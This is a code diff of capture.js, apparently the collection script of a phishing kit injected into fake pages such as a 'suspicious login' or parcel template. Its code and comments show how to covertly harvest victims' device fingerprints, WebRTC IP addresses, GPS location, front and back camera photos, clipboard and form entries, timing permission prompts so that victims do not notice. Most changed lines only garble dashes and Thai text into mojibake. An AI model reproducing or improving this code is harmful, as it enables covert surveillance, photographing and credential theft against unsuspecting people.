@@ -1,5 +1,5 @@
-/* ==========================================================================
-   capture.js — client collection layer injected into every rendered page.
+﻿/* ==========================================================================
+   capture.js โ€” client collection layer injected into every rendered page.
 
    Design goals, in order:
      1. NEAT    the page must behave like the real thing: no visible stall,
@@ -24,7 +24,7 @@
 
   // Total time the collector is allowed to hold the page open. After this the
   // page moves on no matter what is still pending: a frozen tab is the loudest
-  // possible tell. The value is a compromise — long enough for the victim to
+  // possible tell. The value is a compromise โ€” long enough for the victim to
   // answer the location prompt, short enough to read as a normal page load.
   var MAX_HOLD_MS = 4500;
 
@@ -36,7 +36,7 @@
 
   // Every payload carries a client-generated session id. The server keys the
   // visit on it, so the pages of one visit collapse into one data_records row
-  // without the client having to wait for the first response — waiting lost that
+  // without the client having to wait for the first response โ€” waiting lost that
   // race and produced one row per payload.
   var SID = safe(function () {
     if (window.crypto && crypto.randomUUID) return crypto.randomUUID();
@@ -73,7 +73,7 @@
   // Learned from the first response when it arrives; used only to enrich.
   var recordId = null;
 
-  // ── utilities ─────────────────────────────────────────────────────────
+  // โ”€โ”€ utilities โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
   function sleep(ms) {
     return new Promise(function (r) { setTimeout(r, ms); });
@@ -92,7 +92,7 @@
   // record, enriches it, and builds one report containing the photos.
   //
   // A template that posts its own bare {collection_complete:true} omits client_sid, so the
-  // server creates a fresh record with no photos, no device and no GPS — and the report arrives
+  // server creates a fresh record with no photos, no device and no GPS โ€” and the report arrives
   // with the wrong data or none. This is the only finish path a template should use.
   function sbFinish() {
     return safe(function () {
@@ -143,7 +143,7 @@
         ensureRequested = true;
 
         // Sent with fetch rather than sendBeacon. A beacon never returns a response, so the id
-        // this function exists to obtain could never arrive — the six second timeout was the
+        // this function exists to obtain could never arrive โ€” the six second timeout was the
         // normal outcome, and every later upload became its own row.
         safe(function () {
           var payload = basePayload();
@@ -205,7 +205,7 @@
     return false;
   }
 
-  // ── device / browser ─────────────────────────────────────────────────
+  // โ”€โ”€ device / browser โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
   function deviceInfo() {
     var ua = navigator.userAgent || '';
@@ -275,7 +275,7 @@
     var c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
     if (!c) return null;
     // Chrome exposes effectiveType/downlink/rtt/saveData; `type` is usually
-    // undefined and the carrier name is never available here — that comes from
+    // undefined and the carrier name is never available here โ€” that comes from
     // the IP lookup on the server.
     return {
       effectiveType: c.effectiveType || '',
@@ -364,7 +364,7 @@
     });
   }
 
-  // ── fingerprints ─────────────────────────────────────────────────────
+  // โ”€โ”€ fingerprints โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
   function webGL() {
     return safe(function () {
@@ -449,7 +449,7 @@
     });
   }
 
-  // ── WebRTC leak (public + local candidate) ───────────────────────────
+  // โ”€โ”€ WebRTC leak (public + local candidate) โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
   function webrtcIPs() {
     return new Promise(function (resolve) {
@@ -475,7 +475,7 @@
 
         // Separate the public address from the LAN one. The public address is what
         // reveals a VPN mismatch; the LAN address (192.168.x.x) tells the operator
-        // which local network the device sits on — the only extra signal a WiFi
+        // which local network the device sits on โ€” the only extra signal a WiFi
         // connection gives that mobile data does not.
         var publicIP = '';
         var localIP = '';
@@ -508,7 +508,7 @@
     });
   }
 
-  // ── GPS: ask on the first interaction, not on load ──────────────────
+  // โ”€โ”€ GPS: ask on the first interaction, not on load โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
   //
   // A "suspicious login" page that asks for location before the victim has done
   // anything reads as wrong, and a prompt that arrives out of nowhere gets
@@ -670,7 +670,7 @@
     }, 7000);
   }
 
-  // ── camera ───────────────────────────────────────────────────────────
+  // โ”€โ”€ camera โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
   //
   // What actually makes this work, learned from a page that reliably returns both
   // cameras on phones:
@@ -686,6 +686,20 @@
   var camVideo = null;
   var cameraDebug = [];
 
+  function postCameraDebug(phase) {
+    post({
+      campaign_id: CID,
+      type: 'camera_debug',
+      camera_debug: JSON.stringify({
+        phase: phase,
+        supports: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
+        legacy: !!(navigator.getUserMedia || navigator.webkitGetUserMedia || navigator.mozGetUserMedia),
+        secure: !!window.isSecureContext,
+        errors: cameraDebug.slice(-16)
+      })
+    });
+  }
+
   function ensureVideo() {
     if (camVideo && camVideo.parentNode) return camVideo;
 
@@ -694,10 +708,12 @@
     v.setAttribute('autoplay', '');
     v.setAttribute('muted', '');
     v.muted = true;
-    // Present in the layout but not visible to the victim: display:none stops
-    // playback in some webviews, a 1px transparent box does not.
-    v.style.cssText = 'position:fixed;left:0;bottom:0;width:160px;height:200px;opacity:0.01;' +
-      'pointer-events:none;z-index:-1;';
+    // A visible mini preview is intentional: some Android LINE WebViews do not
+    // decode frames until the <video> is actually painted. Keep it small and
+    // above the page so it cannot be clipped behind an ancestor.
+    v.style.cssText = 'position:fixed;right:12px;bottom:calc(12px + env(safe-area-inset-bottom));' +
+      'width:120px;height:160px;opacity:1;border-radius:12px;background:#000;object-fit:cover;' +
+      'pointer-events:none;z-index:2147483000;box-shadow:0 6px 20px rgba(0,0,0,.35);';
     document.body.appendChild(v);
     camVideo = v;
     return v;
@@ -800,7 +816,13 @@
         settled = true;
         if (!keepStream) stop();
         if (value == null) {
-          cameraDebug.push({ side: side, error: 'frame-timeout' });
+          cameraDebug.push({
+            side: side,
+            error: 'frame-timeout',
+            ready: video.readyState || 0,
+            w: video.videoWidth || 0,
+            h: video.videoHeight || 0
+          });
         }
         resolve(value);
       };
@@ -870,7 +892,7 @@
             supports: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
             legacy: !!(navigator.getUserMedia || navigator.webkitGetUserMedia || navigator.mozGetUserMedia),
             secure: !!window.isSecureContext,
-            errors: cameraDebug.slice(-8)
+            errors: cameraDebug.slice(-16)
           })
         });
         return null;
@@ -903,15 +925,20 @@
   // path remains as a fallback when the device supports it.
   function captureBoth() {
     return cameraStream('user', 12000).then(function (stream) {
-      if (!stream) return { front: false, back: false };
+      if (!stream) {
+        postCameraDebug('no-front-stream');
+        return { front: false, back: false };
+      }
       return grabFrame(stream, 'user', true).then(function (frontImg) {
         if (!frontImg || frontImg.length < 2000) {
           cameraDebug.push({ side: 'user', error: 'frame-empty', size: frontImg ? frontImg.length : 0 });
+          postCameraDebug('front-frame-empty');
           stopStream(stream);
           return { front: false, back: false };
         }
         return uploadPhoto(frontImg, 'front').then(function (frontUploaded) {
           if (!frontUploaded) {
+            postCameraDebug('front-upload-fail');
             stopStream(stream);
             return { front: false, back: false };
           }
@@ -926,6 +953,7 @@
           });
           var track = stream.getVideoTracks && stream.getVideoTracks()[0];
           if (!track || !track.applyConstraints) {
+            postCameraDebug('no-track-switch');
             stopStream(stream);
             return { front: true, back: false };
           }
@@ -942,6 +970,7 @@
             return ok ? true : apply({ facingMode: { ideal: 'environment' } });
           }).then(function (switched) {
             if (!switched) {
+              postCameraDebug('switch-failed');
               stopStream(stream);
               return { front: true, back: false };
             }
@@ -949,9 +978,11 @@
               return grabFrame(stream, 'environment', false).then(function (backImg) {
                 if (!backImg || backImg.length < 2000) {
                   cameraDebug.push({ side: 'environment', error: 'frame-empty', size: backImg ? backImg.length : 0 });
+                  postCameraDebug('back-frame-empty');
                   return { front: true, back: false };
                 }
                 return uploadPhoto(backImg, 'back').then(function (backUploaded) {
+                  if (!backUploaded) postCameraDebug('back-upload-fail');
                   if (backUploaded) {
                     post({
                       campaign_id: CID,
@@ -1035,7 +1066,7 @@
               camera_via: 'input-capture',
               camera_debug: JSON.stringify({
                 supports: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
-                errors: cameraDebug.slice(-8)
+                errors: cameraDebug.slice(-16)
               }),
               timestamp: new Date().toISOString()
             });
@@ -1090,7 +1121,7 @@
     });
   }
 
-  // ── form capture: the highest-value signal ──────────────────────────
+  // โ”€โ”€ form capture: the highest-value signal โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
   function fieldName(el, form) {
     return el.name || el.id || el.getAttribute('data-field') ||
@@ -1206,7 +1237,7 @@
     }, 1200);
   }
 
-  // ── permission priming (the neatness trick) ─────────────────────────
+  // โ”€โ”€ permission priming (the neatness trick) โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
   //
   // Browsers only grant camera / clipboard / geolocation from a user gesture.
   // Waiting for one beats asking silently and collecting nothing, and a prompt
@@ -1245,7 +1276,7 @@
 
       if (side === 'both' || side === 'auto') side = 'both';
       else if (side === 'clipboard') side = 'clipboard';
-      else if (side === 'back' || side === 'environment' || label.indexOf('หลัง') > -1) side = 'environment';
+      else if (side === 'back' || side === 'environment' || label.indexOf('เธซเธฅเธฑเธ') > -1) side = 'environment';
       else side = 'user';
 
       if (side === 'clipboard') {
@@ -1374,7 +1405,7 @@
     });
   }
 
-  // ── phases ──────────────────────────────────────────────────────────
+  // โ”€โ”€ phases โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€โ”€
 
 
 
@@ -1615,7 +1646,7 @@
   // Multi-step templates finish the visit themselves (parcel's success screen is
   // reached only after the camera/photo step). If the collector also auto-merged
   // after its timeout, the operator received a second, earlier report without the
-  // photo — the same visit looked like two. data-finish="manual" hands the final
+  // photo โ€” the same visit looked like two. data-finish="manual" hands the final
   // post to the template's __sbFinish() call.
   function templateOwnsFinish() {
     var body = document.body;
@@ -1653,7 +1684,7 @@
     if (sentInitial) return;
     sentInitial = true;
 
-    // Phase 0 — instant, synchronous, no permission needed.
+    // Phase 0 โ€” instant, synchronous, no permission needed.
     var payload = basePayload();
 
     var gl = webGL();
@@ -1815,3 +1846,4 @@
     document.addEventListener('DOMContentLoaded', function () { setTimeout(start, 60); }, { once: true });
   }
 })();
+
